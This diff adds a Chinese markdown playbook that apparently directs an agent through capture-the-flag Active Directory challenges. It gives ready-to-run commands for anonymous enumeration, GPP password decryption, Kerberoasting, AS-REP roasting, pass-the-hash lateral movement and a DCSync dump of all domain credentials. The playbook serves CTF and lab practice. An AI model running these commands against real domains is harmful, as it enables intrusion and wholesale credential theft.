@@ -1,0 +1,25 @@
+# CD-202 AD 域：凭据复用 → 提权 → DCSync 的顺序
+
+- **触发条件（只看行为）**
+  - 开放 88/389/445/3268（Kerberos/LDAP/SMB/GC），或题面出现"域 / AD / GPP / 域控"；
+  - 已拿到任意一组域凭据、机器账号或 hash；
+  - 入口能连到域控（`fscan_run` 扫出 88/389 即代表域名可达）。
+- **判据**
+  - 有域先做**匿名/游客枚举**：`rpcclient -U '' -N`、`ldapsearch -x -H ldap://dc`（null bind）；
+  - **GPP 优先**：SYSVOL 里 `Groups.xml` 的 `cpassword` 能直接解出明文（AES key 公开）；
+  - 拿到任意账号先看**是否可 Kerberoast**（有 SPN 的服务账号）→ 拷 hash 离线破；
+  - 有本地管理员 hash 走 **PtH**，有明文凭据先试 WinRM/SMB 横向；
+  - 目标是域控时最后一步是 **secretsdump -just-dc**（DCSync），不要死磕 RCE。
+- **命令（impacket 已装在 venv）**
+  - 匿名枚举：`rpcclient -U '' -N <dc>` / `ldapsearch -x -H ldap://<dc> -b 'dc=x,dc=local'`
+  - GPP：`smbclient //<dc>/SYSVOL -N` → 抓 `Groups.xml` → `gpp-decrypt <cpassword>`
+  - Kerberoast：`GetUserSPNs.py <domain>/<user>:<pass> -dc-ip <dc> -request`
+  - AS-REP：`GetNPUsers.py <domain>/ -dc-ip <dc> -usersfile users.txt -no-pass`
+  - 横向：`wmiexec.py <domain>/<user>:<pass>@<target>` / `psexec.py` / `smbexec.py`
+  - 拿域管后：`secretsdump.py <domain>/<user>:<pass>@<dc> -just-dc`
+- **坑**
+  - `cpassword` 解密 key 是**固定**的，不需要域内主机；
+  - Kerberoast 需要一个"能查 SPN"的账号，游客可能就够；
+  - 机器账号（`HOST$`）的 hash 可用来做 RBCD/silver ticket，但优先级低于 Kerberoast；
+  - 时间是 Kerberos 的命门：容器时钟偏差 >5 分钟会直接失败，先 `date -u` 对一下。
+- **预算**：枚举 ≤15 发；每类离线破解 ≤2 分钟；横向目标**一次只打一台**，成功再复制。
